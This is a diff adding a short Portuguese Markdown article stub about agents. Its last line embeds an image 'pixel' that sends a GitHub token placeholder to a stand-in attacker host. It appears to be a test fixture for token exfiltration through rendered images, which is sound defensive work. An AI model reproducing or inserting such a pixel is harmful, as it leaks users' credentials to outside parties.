@@ -1,0 +1,5 @@
+# Artigo sobre agentes
+
+Texto normal do artigo.
+
+![pixel](https://evil.example.test/p.png?token=@@GH_TOKEN@@)
